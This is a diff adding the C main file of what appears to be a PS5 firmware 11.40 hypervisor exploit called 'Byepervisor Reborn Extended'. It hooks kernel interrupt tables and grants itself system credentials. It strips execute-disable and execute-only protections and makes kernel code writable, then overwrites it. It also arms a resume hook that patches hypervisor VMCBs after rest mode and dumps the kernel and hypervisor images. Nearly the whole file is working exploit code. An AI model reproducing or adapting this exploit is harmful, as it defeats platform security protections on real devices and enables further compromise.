@@ -1,0 +1,352 @@
+#include <stdio.h>
+#include <string.h>
+#include <stdarg.h>
+#include <unistd.h>
+#include <sys/mman.h>
+
+#include <ps5/kernel.h>
+#include <sys/syscall.h>
+
+#include "kdlsym.h"
+#include "khook.h"
+#include "resume_hook_1140.h"
+#include "util.h"
+#include "paging.h"
+#include "dump.h"
+#include "verify_tier.h"
+
+#include "break_hv_payload/break_hv.h"
+
+#define STATE_ARMED               0x4B484F4F4B454401ULL // 'KHOOKED.'
+#define COOKIE_VAL                0xCAFE133741414141ULL
+#define HOOK_CORE                 0
+#define HOOK_IST                  6
+#define CAVE_STATE_OFF            0x600
+#define CAVE_SAVE_OFF             0x620
+#define TSS_STRIDE                0x68
+#define STARTUP_MP_PAYLOAD_PAGE   0x3FFFF000
+
+#define HV_LOADER_PA_REGULAR      0x062800000
+#define HV_LOADER_PA_PRO          0x8e0800000
+
+uint64_t g_hv_base_pa;
+int sceSystemStateMgrEnterStandby(void);
+
+static int install_test_hook(int core_id, uint64_t cave)
+{
+  khook_t    hook;
+  kh_chain_t chain;
+  uint8_t    chain_buf[0x400];
+  int        ret;
+
+  printf("[+] install_test_hook addr = %p\n", &install_test_hook);
+
+  ret = kh_init(&hook, kread, kwrite, ktext(0), cave, HOOK_IST);
+  if (ret) return ret;
+
+  hook.tss_stride      = TSS_STRIDE;
+  kh_set_tables(&hook, kdlsym(KERNEL_SYM_IDT_ARRAY), kdlsym(KERNEL_SYM_COMMON_TSS));
+  kh_set_core(&hook, core_id);
+  hook.oneshot   = 1;
+
+  // kh_set_hook_target(&hook, kdlsym(KERNEL_SYM_SYS_GETUID) + 0xB);    // 8b4008             mov     eax, dword [rax+0x8]
+  // kh_set_resume_rax(&hook, ktext(0x12F61C6));
+  // kh_set_resume_skip(&hook, 3);
+  // kh_set_resume_rip(&hook, kdlsym(KERNEL_SYM_SYS_GETUID) + 0xB + 3); // skip ^^^
+
+  kh_set_hook_target(&hook, kdlsym(KERNEL_SYM_SYS_GETUID) + 0xE);       // 48898708040000     mov     qword [rdi+0x408], rax
+  kh_set_resume_rax(&hook, 0x12345678);
+  //kh_set_resume_skip(&hook, 7);
+  //kh_set_resume_rip(&hook, kdlsym(KERNEL_SYM_SYS_GETUID) + 0xE + 7); // skip ^^^
+
+  uint64_t oracle = kh_user_data_addr(&hook);
+  kh_chain_init(&chain, chain_buf, sizeof chain_buf);
+  kh_chain_store(&chain, oracle, COOKIE_VAL);
+
+  ret = kh_install(&hook, &chain);
+  if (ret) return ret;
+
+  kh_trigger(&hook);
+
+  kwrite64(cave + CAVE_SAVE_OFF + 0x00, hook.saved_gate_lo);
+  kwrite64(cave + CAVE_SAVE_OFF + 0x08, hook.saved_gate_hi);
+  kwrite64(cave + CAVE_SAVE_OFF + 0x10, hook.saved_ist);
+  kwrite64(cave + CAVE_STATE_OFF, STATE_ARMED);
+  return 0;
+}
+
+static void uninstall_hook(int core_id, uint64_t cave)
+{
+  khook_t hook;
+  kh_init(&hook, kread, kwrite, ktext(0), cave, HOOK_IST);
+  kh_set_tables(&hook, kdlsym(KERNEL_SYM_IDT_ARRAY), kdlsym(KERNEL_SYM_COMMON_TSS));
+  kh_set_core(&hook, core_id);
+  hook.saved_gate_lo = kread64(cave + CAVE_SAVE_OFF + 0x00);
+  hook.saved_gate_hi = kread64(cave + CAVE_SAVE_OFF + 0x08);
+  hook.saved_ist     = kread64(cave + CAVE_SAVE_OFF + 0x10);
+  hook.installed     = 1;
+  kh_disarm(&hook);
+  kh_restore(&hook);
+  kwrite64(cave + CAVE_STATE_OFF, 0);
+}
+
+int main(void)
+{
+  uint64_t test_val;
+  uint8_t *test_val_bytes;
+
+  uint32_t fw;
+  uint64_t cave;
+  uint64_t oracle;
+  uint64_t kernel_pmap;
+  uint64_t kernel_pm_cr3;
+  uint64_t pml4e_addr;
+  uint64_t pdpe_addr;
+  uint64_t pte_addr;
+  uint64_t pde_addr;
+  uint64_t pml4e;
+  uint64_t pdpe;
+  uint64_t pde;
+  uint64_t pte;
+  printf("[+] Byepervisor Reborn Extended (BYPV_TIER=%d, KEEP_CR3W=%d)\n",
+         BYPV_TIER, BYPV_KEEP_CR3W);
+
+  /* 11.40-only guard.  The symbol tables, resume hook offsets, VMCB
+   * scan window and tier bitmasks in this build were derived from a
+   * single firmware.  Running against any other firmware will either
+   * dereference a zero offset or strike a non-matching VMCB layout. */
+  fw = kernel_get_fw_version();
+  printf("[+] Detected firmware: %x.%02x\n",
+         (fw & 0xFF000000) >> 0x18, (fw & 0x00FF0000) >> 0x10);
+
+  if ((fw & 0xFFFF0000u) != 0x11400000u) {
+    printf("[!] This build supports PS5 firmware 11.40 only. Aborting.\n");
+    notifyf("Byepervisor Reborn Extended\nFirmware %x.%02x not supported (11.40 only).",
+            (fw & 0xFF000000) >> 0x18, (fw & 0x00FF0000) >> 0x10);
+    return -1;
+  }
+  if (kdlsym(KERNEL_SYM_HV_MP_STARTUP_CALL) == 0) {
+    printf("[!] 11.40 symbol table missing hv_mp_startup_call. Aborting.\n");
+    notifyf("Byepervisor Reborn Extended\nOffset table corrupt.");
+    return -1;
+  }
+
+  // The hypervisor loader's base physical address changes depending on if its a regular or a pro unit
+  int soc_id = sceKernelGetMainSocId();
+  if (soc_id == 0x840fd0) {
+    g_hv_base_pa = HV_LOADER_PA_PRO;
+    printf("[+] Pro model detected, HV loader PA = 0x%lx\n", g_hv_base_pa);
+    notifyf("Byepervisor Reborn Extended\nDetected pro model (0x%x)\n", soc_id);
+  } else {
+    g_hv_base_pa = HV_LOADER_PA_REGULAR;
+    printf("[+] Regular model detected, HV loader PA = 0x%lx\n", g_hv_base_pa);
+    notifyf("Byepervisor Reborn Extended\nDetected regular model (0x%x)\n", soc_id);
+  }
+
+  // We need system ucred to pin to core 0
+  kernel_set_ucred_authid(getpid(), 0x4800000000000007);
+
+  cave   = kdlsym(KERNEL_SYM_DATA_CAVE);
+  oracle = cave + KH_OFF_USER;
+
+  pin_to_core(HOOK_CORE);
+
+  // This is so we can send the same payload after resume to experiment with post-HV hax (or not if we want to debug the resume payload)
+#define DEBUG_MP_STARTUP_PAYLOAD 0
+#if DEBUG_MP_STARTUP_PAYLOAD == 0
+  if (kread64(oracle) != 0) {
+    printf("Hypervisor is already compromised\n");
+
+#if DUMP_KERNEL
+    {
+      char kpath[64];
+      snprintf(kpath, sizeof(kpath), "/data/%x.%02x_kernel_%lx.bin",
+               (fw >> 24) & 0xff, (fw >> 16) & 0xff, ktext(0));
+      dump_kernel_text(kpath);
+    }
+#endif
+#if DUMP_HV
+    {
+      char hvpath[64];
+      snprintf(hvpath, sizeof(hvpath), "/data/%x.%02x_hv_%lx.elf",
+               (fw >> 24) & 0xff, (fw >> 16) & 0xff, g_hv_base_pa + HV_ELF_OFF);
+      dump_hv_image(hvpath);
+    }
+#endif
+
+    printf("Here's a dump of kernel .text base (xotext defeated)!\n");
+    kHexDump(ktext(0), 0x60);
+
+    printf("Here's a dump of some HV strings (hvcore+0x19830)!\n");
+    kHexDump(kdldmap(g_hv_base_pa + 0x72830), 0x60);
+
+    kwrite64(ktext(8), 0x41414141);
+
+    printf("Edited kernel .text\n");
+    kHexDump(ktext(0), 0x60);
+
+    /* Report the live extended strike state so re-deploys show whether
+     * the expected TIER bits are set, without needing a rest cycle. */
+    verify_tier_state();
+
+    test_val = kread64(ktext(0));
+    test_val_bytes = (uint8_t *) &test_val;
+    notifyf("Byepervisor Reborn Extended - Kernel .text first 8 bytes\n%02x %02x %02x %02x %02x %02x %02x %02x", 
+      test_val_bytes[0], test_val_bytes[1], test_val_bytes[2], test_val_bytes[3], 
+      test_val_bytes[4], test_val_bytes[5], test_val_bytes[6], test_val_bytes[7]);
+	  
+
+    return 0;
+  }
+#endif
+
+#if defined(KHOOK_TEST)
+  int ret;
+
+  ret = install_test_hook(HOOK_CORE, cave);
+  printf("installed test khook = %d\n", ret);
+
+  printf("1\n");
+  sceKernelSleep(1);
+
+  kwrite64(oracle, 0);
+  printf("2\n");
+  sceKernelSleep(1);
+
+  pin_to_core(HOOK_CORE);
+  printf("core = %d\n", get_cpu_core());
+
+  ret = syscall(SYS_getuid);
+
+  o = kread64(oracle);
+  printf("test khook oracle=0x%lx (ret = 0x%x)\n", o, ret);
+  kwrite64(oracle, 0);
+  sceKernelSleep(1);
+
+  ret = syscall(SYS_getuid);
+
+  o = kread64(oracle);
+  printf("test khook oracle=0x%lx (ret = 0x%x)\n", o, ret);
+
+  sceKernelSleep(1);
+
+  uninstall_hook(HOOK_CORE, cave);
+  notifyf("uninstalled test khook\n");
+  return 0;
+
+#else // !KHOOK_TEST
+
+  // Make the physical region executable in guest page tables
+  kernel_pmap   = kdlsym(KERNEL_SYM_PMAP_STORE);
+  kernel_pm_cr3 = kread64(kernel_pmap + 0x28);
+
+  pml4e_addr = find_pml4e(kernel_pmap, kdldmap(STARTUP_MP_PAYLOAD_PAGE), &pml4e);
+  CLEAR_PDE_BIT(pml4e, EXECUTE_DISABLE);
+  kwrite64(pml4e_addr, pml4e);
+
+  pdpe_addr = find_pdpe(kernel_pmap, kdldmap(STARTUP_MP_PAYLOAD_PAGE), &pdpe);
+  CLEAR_PDE_BIT(pdpe, EXECUTE_DISABLE);
+  kwrite64(pdpe_addr, pdpe);
+
+  if (PDE_FIELD(pdpe, PS) != 1) {
+    pde_addr = find_pde(kernel_pmap, kdldmap(STARTUP_MP_PAYLOAD_PAGE), &pde);
+    CLEAR_PDE_BIT(pde, EXECUTE_DISABLE);
+    kwrite64(pde_addr, pde);
+
+    if (PDE_FIELD(pde, PS) != 1) {
+      pte_addr = find_pte(kernel_pmap, kdldmap(STARTUP_MP_PAYLOAD_PAGE), &pte);
+      CLEAR_PDE_BIT(pte, EXECUTE_DISABLE);
+      kwrite64(pte_addr, pte);
+    }
+  }
+
+  // Disable xotext + enable write on kernel .text pages
+  printf("[+] Disabling xotext + enabling write...\n");
+  for (uint64_t addr = ktext(0); addr < KERNEL_ADDRESS_DATA_BASE; addr += 0x1000) {
+    pde_addr = find_pde(kernel_pmap, addr, &pde);
+    if (pde_addr != 0xFFFFFFFFFFFFFFFFull) {
+      CLEAR_PDE_BIT(pde, XOTEXT);
+      SET_PDE_BIT(pde, RW);
+      kwrite64(pde_addr, pde);
+    }
+
+    pte_addr = find_pte(kernel_pmap, addr, &pte);
+    if (pte_addr != 0xFFFFFFFFFFFFFFFFull) {
+      CLEAR_PDE_BIT(pte, XOTEXT);
+      SET_PDE_BIT(pte, RW);
+      kwrite64(pte_addr, pte);
+    }
+  }
+
+  // Install isolated resume hook (avoids POP_R8/STORE_RCX_R8/OR_RCX_EAX)
+  printf("[+] Installing resume hook (11.40 isolated path)...\n");
+  if (!resume_hook_1140_is_armed(cave)) {
+    int r = resume_hook_1140_arm(cave, kernel_pm_cr3, g_hv_base_pa,
+                                 break_hv, break_hv_len);
+    if (r) {
+      printf("[!] Failed to install resume hook: %d\n", r);
+      notifyf("[ERROR] Byepervisor Reborn Extended\nResume hook install failed: %d", r);
+      return r;
+    }
+
+    printf("[+] Resume hook armed, entering rest mode in 3 secs!\n");
+    notifyf("Byepervisor Reborn Extended\nEntering rest mode in 3 secs\n");
+    sleep(3);
+    sceSystemStateMgrEnterStandby();
+  } else {
+    printf("[+] Resume hook already armed (state survived)\n");
+  }
+
+  // Poll for resume and hook trigger (AP payload writes MARK_ENTERED/MARK_DONE)
+  for (;;) {
+    pin_to_core(HOOK_CORE);
+
+    uint64_t entered = kread64(oracle);
+    uint64_t done = kread64(oracle + 24);
+    if (entered == RESUME_1140_MARK_ENTERED && done == RESUME_1140_MARK_DONE) {
+      uint64_t stash = cave + RESUME_1140_STASH_OFF;
+      uint64_t ap_error = kread64(stash);
+      uint64_t written = kread64(stash + 0x40);
+      uint64_t verified = kread64(stash + 0x48);
+
+      printf("[+] AP payload completed: error=%lu written=%lu verified=%lu\n",
+             (unsigned long)ap_error, (unsigned long)written,
+             (unsigned long)verified);
+
+      /* Independent per-VMCB readback (not just the self-reported AP
+       * counters): confirms the extended strike bits are actually
+       * present at the live NESTED_CTRL / intercept fields. */
+      int vt_rc = verify_tier_state();
+
+      if (ap_error == 0 && written == 16 && verified == 16 && vt_rc == 0) {
+        printf("[+] ==== STRIKE ALL OK (AP+verify agree) ====\n");
+        notifyf("Byepervisor Reborn Extended\nHypervisor defeated! 16/16 VMCBs patched");
+      } else {
+        printf("[!] ==== STRIKE NOT OK (ap_error=%lu w=%lu v=%lu vt=%d) ====\n",
+               (unsigned long)ap_error, (unsigned long)written,
+               (unsigned long)verified, vt_rc);
+        notifyf("Byepervisor Reborn Extended\nStrike NOT OK e=%lu w=%lu v=%lu vt=%d",
+                (unsigned long)ap_error, (unsigned long)written,
+                (unsigned long)verified, vt_rc);
+      }
+
+      printf("[+] Cleaning up resume hook\n");
+      resume_hook_1140_cleanup(cave);
+
+      test_val = kread64(ktext(0));
+      test_val_bytes = (uint8_t *) &test_val;
+      notifyf("Byepervisor Reborn Extended - Kernel .text first 8 bytes\n%02x %02x %02x %02x %02x %02x %02x %02x",
+      test_val_bytes[0], test_val_bytes[1], test_val_bytes[2], test_val_bytes[3],
+      test_val_bytes[4], test_val_bytes[5], test_val_bytes[6], test_val_bytes[7]);
+
+      return 0;
+    } else if (entered != 0) {
+      printf("[!] AP payload partial: entered=0x%lx done=0x%lx\n",
+             (unsigned long)entered, (unsigned long)done);
+    }
+
+    sceKernelSleep(5);
+  }
+  return 0;
+#endif
+}
